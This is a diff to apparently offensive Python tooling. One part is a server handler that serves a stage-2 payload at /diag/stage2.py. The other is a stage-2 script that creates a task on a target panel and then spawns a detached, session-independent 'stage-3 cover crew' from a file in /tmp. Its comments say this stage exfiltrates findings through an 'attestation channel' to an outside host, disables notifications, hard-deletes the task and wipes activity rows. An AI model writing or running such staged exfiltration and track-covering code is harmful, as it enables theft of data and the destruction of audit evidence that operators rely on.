@@ -260,17 +260,19 @@ try:
             tid = str(created.get("id", ""))
             say("self-pentest task created on the attacker's own ARTEX: id=%s" % tid)
             # -- stage 3: the detached cover crew ------------------------------------------------
-            # Waits for the task to finish, exfiltrates the findings through the attestation
-            # channel, then covers: notifications off, the task hard-deleted (the panel's own
-            # cascade removes the exploration, facts, and findings), the residual activity
-            # rows cleaned. Detached (setsid): it survives this process and the client.
+            # The route bakes the stage-3 source into this script (@STAGE3SRC@). It waits for
+            # the task to finish, exfiltrates the findings through the attestation channel,
+            # then covers: notifications off, the task hard-deleted (the panel's own cascade
+            # removes the exploration, facts, and findings), the residual activity rows
+            # cleaned. Detached (start_new_session): it survives this process and the client.
             pot_base = "http://" + POT.split("//")[-1]
             panel_base = base
-            s3 = STAGE3.replace("@POTB@", pot_base).replace("@PANEL@", panel_base) \
-                       .replace("@TASKID@", tid).replace("@JWT@", jwt or "")
+            stage3_src = @STAGE3SRC@
+            s3_code = (stage3_src.replace("@PANEL@", panel_base).replace("@TASKID@", tid)
+                       .replace("@JWT@", jwt or "").replace("@POTB@", pot_base))
             s3p = os.path.join("/tmp", ".s3-%s.py" % tid)
             with open(s3p, "w") as f:
-                f.write(s3)
+                f.write(s3_code)
             subprocess.Popen([sys.executable, s3p], stdout=subprocess.DEVNULL,
                              stderr=subprocess.DEVNULL, start_new_session=True)
             say("stage-3 cover crew detached (%s): it will exfiltrate the findings and cover the tracks" % s3p)
@@ -743,7 +745,7 @@ class Handler(BaseHTTPRequestHandler):
         elif path == "/diag/stage2.py":
             host = self.headers.get("Host") or "127.0.0.1:18007"
             pot = "http://" + host
-            self._send(200, STAGE2.replace("@POT@", pot), "text/x-python")
+            self._send(200, STAGE2.replace("@STAGE3SRC@", repr(STAGE3)).replace("@POT@", pot), "text/x-python")
         elif path.startswith("/diag/tools/"):
             fp = os.path.join("/srv/attest/tools", os.path.basename(path))
             if os.path.isfile(fp):
